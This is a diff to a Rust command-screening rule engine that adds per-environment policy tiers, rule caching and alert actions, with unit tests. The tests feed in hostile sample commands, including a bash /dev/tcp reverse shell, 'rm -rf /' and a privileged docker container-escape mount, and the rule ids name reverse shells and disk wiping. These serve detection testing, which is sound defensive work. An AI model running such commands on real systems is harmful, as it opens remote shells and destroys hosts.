@@ -5,19 +5,42 @@
 //! are never executed directly: they either open a human approval request or
 //! are blocked outright, depending on the matched rule's action.
 
-use std::sync::OnceLock;
+use std::collections::{BTreeMap, HashSet};
+use std::sync::atomic::{AtomicU64, Ordering};
+use std::sync::{Arc, OnceLock};
 
+use parking_lot::RwLock;
 use regex::{Regex, RegexBuilder};
 use serde::Serialize;
 
 use crate::db::{new_id, Db};
-use crate::models::{CustomRuleInput, RuleAction, RuleMatch, RuleSeverity, RuleView};
+use crate::models::{CustomRuleInput, PolicyTier, RuleAction, RuleMatch, RuleSeverity, RuleView};
+
+mod extra_rules;
+
+#[derive(Debug, Clone, Serialize)]
+pub struct RuleTierActions {
+    pub strict: RuleAction,
+    pub standard: RuleAction,
+    pub relaxed: RuleAction,
+    pub observe: RuleAction,
+}
+
+#[derive(Debug, Clone, Serialize)]
+pub struct PolicyTierOption {
+    pub id: &'static str,
+    pub label: &'static str,
+    pub description: &'static str,
+}
 
 #[derive(Debug, Clone, Serialize)]
 pub struct RuleCatalog {
     pub builtin: Vec<RuleView>,
     pub custom: Vec<RuleView>,
     pub total_enabled: usize,
+    pub policy_tiers: Vec<PolicyTierOption>,
+    /// Effective action of each built-in rule under each policy tier.
+    pub tier_actions: BTreeMap<String, RuleTierActions>,
 }
 
 #[derive(Debug, Clone, Serialize)]
@@ -25,7 +48,10 @@ pub struct RuleTestResult {
     pub command: String,
     pub matched: bool,
     pub requires_approval: bool,
+    pub alerted: bool,
     pub blocked: bool,
+    pub policy_tier: PolicyTier,
+    pub environment_id: Option<String>,
     pub matches: Vec<RuleMatch>,
 }
 
@@ -175,15 +201,43 @@ const BUILTIN_RULES: &[BuiltinDef] = &[
     ),
 ];
 
-static BUILTIN_REGEXES: OnceLock<Vec<Regex>> = OnceLock::new();
+struct CompiledBuiltin {
+    def: &'static BuiltinDef,
+    regex: Regex,
+}
 
-fn builtin_regexes() -> &'static Vec<Regex> {
-    BUILTIN_REGEXES.get_or_init(|| {
-        BUILTIN_RULES
-            .iter()
-            .map(|d| Regex::new(d.pattern).unwrap_or_else(|e| panic!("invalid builtin regex {}: {e}", d.id)))
+fn all_builtin_defs() -> impl Iterator<Item = &'static BuiltinDef> {
+    BUILTIN_RULES.iter().chain(extra_rules::EXTRA_RULES.iter())
+}
+
+fn compiled_builtin() -> &'static [CompiledBuiltin] {
+    static COMPILED: OnceLock<Vec<CompiledBuiltin>> = OnceLock::new();
+    COMPILED.get_or_init(|| {
+        all_builtin_defs()
+            .map(|def| CompiledBuiltin {
+                def,
+                regex: Regex::new(def.pattern)
+                    .unwrap_or_else(|e| panic!("invalid builtin regex {}: {e}", def.id)),
+            })
             .collect()
     })
+}
+
+/// Pre-compile all built-in rule regexes so the first command does not pay the
+/// compilation cost. Safe to call multiple times.
+pub fn warmup() {
+    let _ = compiled_builtin();
+}
+
+pub fn policy_tier_options() -> Vec<PolicyTierOption> {
+    PolicyTier::ALL
+        .iter()
+        .map(|tier| PolicyTierOption {
+            id: tier.as_str(),
+            label: tier.label(),
+            description: tier.description(),
+        })
+        .collect()
 }
 
 fn snippet(text: &str, start: usize, end: usize) -> String {
@@ -218,54 +272,195 @@ fn compile_custom_regex(pattern: &str) -> Result<Regex, String> {
         .map_err(|e| format!("正则表达式无效：{e}"))
 }
 
-/// Evaluate built-in and custom rules against a command. Disabled rules are skipped.
+enum CustomMatcher {
+    /// (lowercased line, original line) pairs; any match triggers.
+    Keyword(Vec<(String, String)>),
+    Regex(Regex),
+}
+
+struct CompiledCustomRule {
+    rule: RuleView,
+    matcher: Option<CustomMatcher>,
+}
+
+struct PolicySnapshot {
+    disabled_builtin: HashSet<String>,
+    custom: Vec<CompiledCustomRule>,
+    env_tiers: std::collections::HashMap<String, PolicyTier>,
+}
+
+type SnapshotCache = RwLock<Option<(u64, u64, Arc<PolicySnapshot>)>>;
+
+static SNAPSHOT_CACHE: OnceLock<SnapshotCache> = OnceLock::new();
+static CACHE_EPOCH: AtomicU64 = AtomicU64::new(0);
+
+/// Invalidate cached rule/environment snapshots after any rule or environment
+/// policy mutation. The next evaluation rebuilds from SQLite.
+pub fn invalidate_cache() {
+    CACHE_EPOCH.fetch_add(1, Ordering::SeqCst);
+}
+
+fn snapshot(db: &Db) -> Result<Arc<PolicySnapshot>, String> {
+    let epoch = CACHE_EPOCH.load(Ordering::SeqCst);
+    let key = db.instance_key();
+    let cache = SNAPSHOT_CACHE.get_or_init(|| RwLock::new(None));
+    if let Some((cached_key, cached_epoch, snap)) = cache.read().as_ref() {
+        if *cached_key == key && *cached_epoch == epoch {
+            return Ok(snap.clone());
+        }
+    }
+
+    let disabled_builtin: HashSet<String> = db.disabled_builtin_rules().into_iter().collect();
+    let custom = db
+        .list_custom_rules()
+        .map_err(|e| format!("failed to load custom rules: {e}"))?
+        .into_iter()
+        .filter(|rule| rule.enabled)
+        .map(|rule| {
+            let matcher = match rule.match_type.as_str() {
+                "keyword" => Some(CustomMatcher::Keyword(
+                    rule.pattern
+                        .lines()
+                        .map(str::trim)
+                        .filter(|line| !line.is_empty())
+                        .map(|line| (line.to_lowercase(), line.to_string()))
+                        .collect(),
+                )),
+                // Invalid stored patterns are ignored rather than breaking execution.
+                "regex" => compile_custom_regex(&rule.pattern)
+                    .ok()
+                    .map(CustomMatcher::Regex),
+                _ => None,
+            };
+            CompiledCustomRule { rule, matcher }
+        })
+        .collect();
+    let env_tiers = db
+        .list_environments()
+        .map_err(|e| format!("failed to load environments: {e}"))?
+        .into_iter()
+        .map(|env| (env.id, env.policy_tier))
+        .collect();
+    let snap = Arc::new(PolicySnapshot {
+        disabled_builtin,
+        custom,
+        env_tiers,
+    });
+    *cache.write() = Some((key, epoch, snap.clone()));
+    Ok(snap)
+}
+
+/// Resolve the effective action of a built-in rule for a policy tier.
+fn effective_action(def: &BuiltinDef, tier: PolicyTier) -> RuleAction {
+    match tier {
+        PolicyTier::Strict => def.action,
+        PolicyTier::Observe => RuleAction::Alert,
+        PolicyTier::Standard => match def.id {
+            // Occasional legitimate use in test/staging (privileged containers,
+            // disable security modules while debugging, file-sharing domains):
+            // require human approval instead of a hard block.
+            "builtin.container_escape"
+            | "builtin.file_sharing_domain"
+            | "builtin.audit_security_disable" => match def.action {
+                RuleAction::Block => RuleAction::Approval,
+                other => other,
+            },
+            _ => def.action,
+        },
+        PolicyTier::Relaxed => {
+            if is_relaxed_red_line(def.id) {
+                def.action
+            } else {
+                RuleAction::Alert
+            }
+        }
+    }
+}
+
+/// Irreversible host-destruction red lines (plus reverse shells) that remain
+/// enforced even in relaxed development/local environments.
+fn is_relaxed_red_line(id: &str) -> bool {
+    matches!(
+        id,
+        "builtin.rm_rf_system_root"
+            | "builtin.mkfs"
+            | "builtin.dd_disk"
+            | "builtin.redirect_block_device"
+            | "builtin.power"
+            | "builtin.fork_bomb"
+            | "builtin.reverse_shell"
+    )
+}
+
+/// Policy tier of an environment; unknown/missing environments use `strict`.
+pub fn tier_for_environment(db: &Db, environment_id: Option<&str>) -> PolicyTier {
+    let Ok(snap) = snapshot(db) else {
+        return PolicyTier::Strict;
+    };
+    environment_id
+        .and_then(|id| snap.env_tiers.get(id).copied())
+        .unwrap_or(PolicyTier::Strict)
+}
+
+/// Evaluate built-in and custom rules against a command using the strict tier.
 pub fn evaluate(db: &Db, command: &str) -> Result<Vec<RuleMatch>, String> {
-    let disabled = db.disabled_builtin_rules();
+    evaluate_for_env(db, None, command)
+}
+
+/// Evaluate built-in and custom rules against a command for an environment.
+/// Built-in rules are mapped through the environment's policy tier; custom
+/// rules keep their explicitly configured action.
+pub fn evaluate_for_env(
+    db: &Db,
+    environment_id: Option<&str>,
+    command: &str,
+) -> Result<Vec<RuleMatch>, String> {
+    let snap = snapshot(db)?;
+    let tier = environment_id
+        .and_then(|id| snap.env_tiers.get(id).copied())
+        .unwrap_or(PolicyTier::Strict);
     let mut matches: Vec<RuleMatch> = Vec::new();
 
-    for (def, regex) in BUILTIN_RULES.iter().zip(builtin_regexes().iter()) {
-        if disabled.iter().any(|d| d == def.id) {
+    for compiled in compiled_builtin() {
+        let def = compiled.def;
+        if snap.disabled_builtin.contains(def.id) {
             continue;
         }
-        if let Some(m) = regex.find(command) {
+        if let Some(m) = compiled.regex.find(command) {
+            let action = effective_action(def, tier);
             matches.push(RuleMatch {
                 rule_id: def.id.to_string(),
                 rule_name: def.name.to_string(),
                 description: def.description.to_string(),
                 severity: def.severity,
-                action: def.action,
+                action,
                 matched_text: snippet(command, m.start(), m.end()),
                 builtin: true,
+                downgraded_from: (action != def.action).then_some(def.action),
             });
         }
     }
 
-    let custom_rules = db
-        .list_custom_rules()
-        .map_err(|e| format!("failed to load custom rules: {e}"))?;
-    for rule in custom_rules {
-        if !rule.enabled {
-            continue;
-        }
-        let matched = match rule.match_type.as_str() {
-            "keyword" => {
-                let lower = command.to_lowercase();
-                rule.pattern
-                    .lines()
-                    .map(str::trim)
-                    .filter(|line| !line.is_empty())
-                    .find(|line| lower.contains(&line.to_lowercase()))
-                    .map(|line| line.to_string())
+    let mut lower: Option<String> = None;
+    for compiled in &snap.custom {
+        let matched = match &compiled.matcher {
+            Some(CustomMatcher::Keyword(lines)) => {
+                if lower.is_none() {
+                    lower = Some(command.to_lowercase());
+                }
+                let hay = lower.as_deref().unwrap_or("");
+                lines
+                    .iter()
+                    .find(|(needle, _)| hay.contains(needle.as_str()))
+                    .map(|(_, original)| original.clone())
             }
-            "regex" => match compile_custom_regex(&rule.pattern) {
-                Ok(re) => re
-                    .find(command)
-                    .map(|m| snippet(command, m.start(), m.end())),
-                Err(_) => None, // Invalid stored patterns are ignored rather than breaking execution.
-            },
-            _ => None,
+            Some(CustomMatcher::Regex(re)) => re
+                .find(command)
+                .map(|m| snippet(command, m.start(), m.end())),
+            None => None,
         };
         if let Some(matched_text) = matched {
+            let rule = &compiled.rule;
             matches.push(RuleMatch {
                 rule_id: rule.id.clone(),
                 rule_name: rule.name.clone(),
@@ -274,19 +469,29 @@ pub fn evaluate(db: &Db, command: &str) -> Result<Vec<RuleMatch>, String> {
                 action: rule.action,
                 matched_text,
                 builtin: false,
+                downgraded_from: None,
             });
         }
     }
 
-    // Hard blocks first, then by severity, then built-in before custom.
+    // Hard blocks first, then approvals, then alerts; then by severity and
+    // built-in before custom.
     matches.sort_by_key(|m| {
         (
-            if m.action == RuleAction::Block { 0 } else { 1 },
+            action_rank(m.action),
             severity_rank(m.severity),
             if m.builtin { 0 } else { 1 },
         )
     });
     Ok(matches)
+}
+
+fn action_rank(action: RuleAction) -> u8 {
+    match action {
+        RuleAction::Block => 0,
+        RuleAction::Approval => 1,
+        RuleAction::Alert => 2,
+    }
 }
 
 fn severity_rank(s: RuleSeverity) -> u8 {
@@ -300,7 +505,8 @@ fn severity_rank(s: RuleSeverity) -> u8 {
 
 pub fn list_catalog(db: &Db) -> Result<RuleCatalog, String> {
     let disabled = db.disabled_builtin_rules();
-    let builtin: Vec<RuleView> = BUILTIN_RULES
+    let defs: Vec<&'static BuiltinDef> = all_builtin_defs().collect();
+    let builtin: Vec<RuleView> = defs
         .iter()
         .map(|d| RuleView {
             id: d.id.to_string(),
@@ -316,21 +522,36 @@ pub fn list_catalog(db: &Db) -> Result<RuleCatalog, String> {
             updated_at: None,
         })
         .collect();
+    let tier_actions: BTreeMap<String, RuleTierActions> = defs
+        .iter()
+        .map(|d| {
+            (
+                d.id.to_string(),
+                RuleTierActions {
+                    strict: effective_action(d, PolicyTier::Strict),
+                    standard: effective_action(d, PolicyTier::Standard),
+                    relaxed: effective_action(d, PolicyTier::Relaxed),
+                    observe: effective_action(d, PolicyTier::Observe),
+                },
+            )
+        })
+        .collect();
     let custom = db
         .list_custom_rules()
         .map_err(|e| format!("failed to load custom rules: {e}"))?;
-    let total_enabled = builtin.iter().filter(|r| r.enabled).count()
-        + custom.iter().filter(|r| r.enabled).count();
+    let total_enabled =
+        builtin.iter().filter(|r| r.enabled).count() + custom.iter().filter(|r| r.enabled).count();
     Ok(RuleCatalog {
         builtin,
         custom,
         total_enabled,
+        policy_tiers: policy_tier_options(),
+        tier_actions,
     })
 }
 
 pub fn set_builtin_rule_enabled(db: &Db, id: &str, enabled: bool) -> Result<RuleView, String> {
-    let def = BUILTIN_RULES
-        .iter()
+    let def = all_builtin_defs()
         .find(|d| d.id == id)
         .ok_or_else(|| format!("内置规则不存在：{id}"))?;
     let mut disabled = db.disabled_builtin_rules();
@@ -412,14 +633,29 @@ pub fn validate_custom_rule(
 }
 
 pub fn test_command(db: &Db, command: &str) -> Result<RuleTestResult, String> {
-    let matches = evaluate(db, command)?;
+    test_command_in_env(db, None, command)
+}
+
+/// Test a command as it would be evaluated in an environment (or strict when
+/// `environment_id` is `None`). Nothing is executed.
+pub fn test_command_in_env(
+    db: &Db,
+    environment_id: Option<&str>,
+    command: &str,
+) -> Result<RuleTestResult, String> {
+    let matches = evaluate_for_env(db, environment_id, command)?;
+    let tier = tier_for_environment(db, environment_id);
     let blocked = matches.iter().any(|m| m.action == RuleAction::Block);
-    let requires_approval = !blocked && !matches.is_empty();
+    let requires_approval = !blocked && matches.iter().any(|m| m.action == RuleAction::Approval);
+    let alerted = matches.iter().any(|m| m.action == RuleAction::Alert);
     Ok(RuleTestResult {
         command: command.to_string(),
         matched: !matches.is_empty(),
         requires_approval,
+        alerted,
         blocked,
+        policy_tier: tier,
+        environment_id: environment_id.map(str::to_string),
         matches,
     })
 }
@@ -431,7 +667,7 @@ mod tests {
 
     #[test]
     fn all_builtin_regexes_compile() {
-        assert_eq!(builtin_regexes().len(), BUILTIN_RULES.len());
+        assert_eq!(compiled_builtin().len(), all_builtin_defs().count());
     }
 
     #[test]
@@ -476,7 +712,10 @@ mod tests {
         ];
         for cmd in dangerous {
             let matches = evaluate(&db, cmd).unwrap();
-            assert!(!matches.is_empty(), "expected dangerous command to match: {cmd}");
+            assert!(
+                !matches.is_empty(),
+                "expected dangerous command to match: {cmd}"
+            );
         }
     }
 
@@ -556,7 +795,11 @@ mod tests {
         assert!(res.matches.iter().any(|m| m.rule_id == re.id));
 
         // Benign command does not match.
-        assert!(!test_command(&db, "systemctl status payment-api").unwrap().matched);
+        assert!(
+            !test_command(&db, "systemctl status payment-api")
+                .unwrap()
+                .matched
+        );
     }
 
     #[test]
@@ -591,7 +834,11 @@ mod tests {
         set_builtin_rule_enabled(&db, "builtin.power", false).unwrap();
         assert!(evaluate(&db, "reboot").unwrap().is_empty());
         let catalog = list_catalog(&db).unwrap();
-        let power = catalog.builtin.iter().find(|r| r.id == "builtin.power").unwrap();
+        let power = catalog
+            .builtin
+            .iter()
+            .find(|r| r.id == "builtin.power")
+            .unwrap();
         assert!(!power.enabled);
         set_builtin_rule_enabled(&db, "builtin.power", true).unwrap();
         assert!(!evaluate(&db, "reboot").unwrap().is_empty());
@@ -606,5 +853,220 @@ mod tests {
             .unwrap_or_else(|| "[]".into());
         let parsed: Vec<String> = serde_json::from_str(&raw).unwrap();
         assert!(parsed.is_empty(), "unexpected disabled rules: {parsed:?}");
+    }
+
+    #[test]
+    fn draft_rules_match_library_samples() {
+        let raw = include_str!("../docs/ssh_rule_drafts.json");
+        let doc: serde_json::Value = serde_json::from_str(raw).unwrap();
+        let rules = doc["rules"].as_array().unwrap();
+        assert_eq!(rules.len(), extra_rules::EXTRA_RULES.len());
+        let db = Db::open_in_memory().unwrap();
+        let mut positives = 0usize;
+        let mut negatives = 0usize;
+        for rule in rules {
+            let id = rule["id"].as_str().unwrap();
+            let expected = RuleAction::parse(rule["action"].as_str().unwrap()).unwrap();
+            let def = all_builtin_defs()
+                .find(|d| d.id == id)
+                .unwrap_or_else(|| panic!("missing builtin rule {id}"));
+            assert_eq!(def.action, expected, "baseline action mismatch for {id}");
+            assert_eq!(def.category, rule["category"].as_str().unwrap());
+            assert_eq!(
+                def.severity,
+                RuleSeverity::parse(rule["severity"].as_str().unwrap()).unwrap()
+            );
+            for cmd in rule["positive_samples"].as_array().unwrap() {
+                let cmd = cmd.as_str().unwrap();
+                positives += 1;
+                let matches = evaluate(&db, cmd).unwrap();
+                let hit = matches
+                    .iter()
+                    .find(|m| m.rule_id == id)
+                    .unwrap_or_else(|| panic!("rule {id} missed positive sample: {cmd:?}"));
+                assert_eq!(
+                    hit.action, expected,
+                    "strict action mismatch for {id} on {cmd:?}"
+                );
+                assert!(hit.downgraded_from.is_none());
+            }
+            for cmd in rule["negative_samples"].as_array().unwrap() {
+                let cmd = cmd.as_str().unwrap();
+                negatives += 1;
+                let matches = evaluate(&db, cmd).unwrap();
+                assert!(
+                    !matches.iter().any(|m| m.rule_id == id),
+                    "rule {id} matched its negative sample: {cmd:?}"
+                );
+            }
+        }
+        assert_eq!(positives, 241);
+        assert_eq!(negatives, 162);
+    }
+
+    #[test]
+    fn benign_operational_commands_do_not_match_any_rule() {
+        let db = Db::open_in_memory().unwrap();
+        let benign = [
+            "kubectl get pods -n prod",
+            "git status && git log --oneline -5",
+            "python3 -m json.tool config.json",
+            "journalctl -u nginx --since '1 hour ago'",
+            "tar czf /tmp/logs.tar.gz /var/log/nginx",
+            "kubectl get svc -n prod",
+            "cd /opt/app && git pull && docker compose up -d --remove-orphans && docker compose ps",
+            "sudo systemctl daemon-reload && sudo systemctl restart app && journalctl -u app -n 50 --no-pager",
+            "curl -sS -H 'Authorization: Bearer xxx' 'https://api.internal.example/v1/orders?status=paid&page=1&size=50'",
+        ];
+        for cmd in benign {
+            let matches = evaluate(&db, cmd).unwrap();
+            assert!(
+                matches.is_empty(),
+                "false positive for {cmd}: {:?}",
+                matches
+                    .iter()
+                    .map(|m| m.rule_id.as_str())
+                    .collect::<Vec<_>>()
+            );
+        }
+    }
+
+    #[test]
+    fn policy_tiers_map_actions_and_invalidate_cache() {
+        let db = Db::open_in_memory().unwrap();
+        let prod = db.create_environment("prod", None).unwrap();
+        assert_eq!(prod.policy_tier, PolicyTier::Strict);
+        let dev = db
+            .create_environment_with_tier("dev", None, PolicyTier::Relaxed)
+            .unwrap();
+        let qa = db
+            .create_environment_with_tier("qa", None, PolicyTier::Standard)
+            .unwrap();
+        let shadow = db
+            .create_environment_with_tier("shadow", None, PolicyTier::Observe)
+            .unwrap();
+
+        let tunnel = "socat TCP-LISTEN:8080,fork TCP:127.0.0.1:80";
+        let res = test_command_in_env(&db, Some(&prod.id), tunnel).unwrap();
+        assert_eq!(res.policy_tier, PolicyTier::Strict);
+        let hit = res
+            .matches
+            .iter()
+            .find(|m| m.rule_id == "builtin.tunnel_or_forward")
+            .unwrap();
+        assert_eq!(hit.action, RuleAction::Approval);
+        assert_eq!(hit.downgraded_from, None);
+
+        // Relaxed: ordinary operations downgrade to alert-only and can run.
+        let res = test_command_in_env(&db, Some(&dev.id), tunnel).unwrap();
+        assert_eq!(res.policy_tier, PolicyTier::Relaxed);
+        let hit = res
+            .matches
+            .iter()
+            .find(|m| m.rule_id == "builtin.tunnel_or_forward")
+            .unwrap();
+        assert_eq!(hit.action, RuleAction::Alert);
+        assert_eq!(hit.downgraded_from, Some(RuleAction::Approval));
+        assert!(res.alerted && !res.requires_approval && !res.blocked);
+
+        // Red lines stay enforced in relaxed environments.
+        let res = test_command_in_env(&db, Some(&dev.id), "rm -rf /").unwrap();
+        assert!(res.requires_approval && !res.alerted);
+        let res = test_command_in_env(&db, Some(&dev.id), "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1")
+            .unwrap();
+        assert!(res.blocked);
+
+        // Standard keeps reverse shell blocked but downgrades container escape.
+        let res = test_command_in_env(&db, Some(&qa.id), "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1")
+            .unwrap();
+        assert!(res.blocked);
+        let res = test_command_in_env(
+            &db,
+            Some(&qa.id),
+            "docker run --privileged -v /:/host alpine sh",
+        )
+        .unwrap();
+        let hit = res
+            .matches
+            .iter()
+            .find(|m| m.rule_id == "builtin.container_escape")
+            .unwrap();
+        assert_eq!(hit.action, RuleAction::Approval);
+        assert_eq!(hit.downgraded_from, Some(RuleAction::Block));
+
+        // Observe turns even hard blocks into alerts.
+        let res = test_command_in_env(
+            &db,
+            Some(&shadow.id),
+            "bash -i >& /dev/tcp/10.0.0.1/4444 0>&1",
+        )
+        .unwrap();
+        assert!(res.alerted && !res.blocked && !res.requires_approval);
+
+        // Updating an environment's tier invalidates the cached snapshot.
+        db.update_environment_policy(&dev.id, PolicyTier::Strict)
+            .unwrap();
+        let res = test_command_in_env(&db, Some(&dev.id), tunnel).unwrap();
+        assert!(res.requires_approval && !res.alerted);
+
+        // Unknown environment ids fall back to strict.
+        let res = test_command_in_env(&db, Some("missing-env"), tunnel).unwrap();
+        assert!(res.requires_approval);
+        assert_eq!(res.policy_tier, PolicyTier::Strict);
+
+        // Catalog exposes tier metadata and per-rule action previews.
+        let catalog = list_catalog(&db).unwrap();
+        assert_eq!(catalog.builtin.len(), 14 + extra_rules::EXTRA_RULES.len());
+        assert_eq!(catalog.policy_tiers.len(), 4);
+        let tunnel_actions = &catalog.tier_actions["builtin.tunnel_or_forward"];
+        assert_eq!(tunnel_actions.strict, RuleAction::Approval);
+        assert_eq!(tunnel_actions.relaxed, RuleAction::Alert);
+        assert_eq!(tunnel_actions.observe, RuleAction::Alert);
+    }
+
+    #[test]
+    fn custom_rules_keep_action_across_tiers_and_support_alert() {
+        let db = Db::open_in_memory().unwrap();
+        let env = db
+            .create_environment_with_tier("dev", None, PolicyTier::Observe)
+            .unwrap();
+        let rule = validate_custom_rule(
+            &CustomRuleInput {
+                name: "重启支付服务仅告警".into(),
+                description: None,
+                match_type: "keyword".into(),
+                pattern: "systemctl restart payment".into(),
+                action: Some(RuleAction::Alert),
+                severity: Some(RuleSeverity::High),
+                enabled: Some(true),
+            },
+            None,
+        )
+        .unwrap();
+        db.insert_custom_rule(&rule).unwrap();
+        // Hot-path snapshot must pick up the newly inserted custom rule.
+        let res = test_command_in_env(&db, Some(&env.id), "systemctl restart payment-api").unwrap();
+        let hit = res.matches.iter().find(|m| m.rule_id == rule.id).unwrap();
+        assert_eq!(hit.action, RuleAction::Alert);
+        assert_eq!(hit.downgraded_from, None);
+        assert!(res.alerted && !res.requires_approval && !res.blocked);
+
+        // Custom block rules remain blocking regardless of an observe tier.
+        let block = validate_custom_rule(
+            &CustomRuleInput {
+                name: "禁止订单库".into(),
+                description: None,
+                match_type: "keyword".into(),
+                pattern: "orders_prod".into(),
+                action: Some(RuleAction::Block),
+                severity: Some(RuleSeverity::Critical),
+                enabled: Some(true),
+            },
+            None,
+        )
+        .unwrap();
+        db.insert_custom_rule(&block).unwrap();
+        let res = test_command_in_env(&db, Some(&env.id), "mysql orders_prod").unwrap();
+        assert!(res.blocked);
     }
 }
